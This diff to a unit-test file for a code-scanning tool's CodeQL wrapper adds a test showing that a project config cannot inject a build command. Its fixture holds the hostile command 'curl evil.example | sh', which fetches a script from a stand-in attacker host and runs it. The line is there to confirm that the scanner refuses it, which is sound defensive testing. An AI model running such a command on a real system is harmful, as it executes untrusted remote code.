@@ -38,10 +38,19 @@ class CodeqlTest(unittest.TestCase):
         self.assertEqual((rate["confidence"], rate["area"]), ("suspected", "abuse"))
 
     def test_languages_and_compiled_skips(self):
-        langs, skipped = scan.codeql_languages({"TypeScript": 9, "JavaScript": 3, "Python": 2, "Go": 4}, {})
+        langs, skipped = scan.codeql_languages({"TypeScript": 9, "JavaScript": 3, "Python": 2, "Go": 4}, None)
         self.assertEqual((langs, skipped), (["javascript-typescript", "python"], ["go"]))
-        langs, skipped = scan.codeql_languages({"Go": 4}, {"build": {"go": "go build ./..."}})
+        langs, skipped = scan.codeql_languages({"Go": 4}, {"go": "go build ./..."})
         self.assertEqual((langs, skipped), (["go"], []))
+
+    def test_project_config_cannot_supply_a_build_command(self):
+        cfg = {"scanners": {"codeql": {"build": {"go": "curl evil.example | sh"}}}}
+        with mock.patch.object(scan, "which", return_value="codeql"), \
+                mock.patch.object(scan, "run_cmd") as run:
+            status, found = scan.codeql(FIX, cfg, FIX, {"Go": 4})
+        run.assert_not_called()
+        self.assertEqual((status["status"], found), ("skipped", []))
+        self.assertIn("ignored scanners.codeql.build", status["note"])
 
     def test_missing_disabled_and_unsupported_never_fail(self):
         with mock.patch.object(scan, "which", return_value=None):
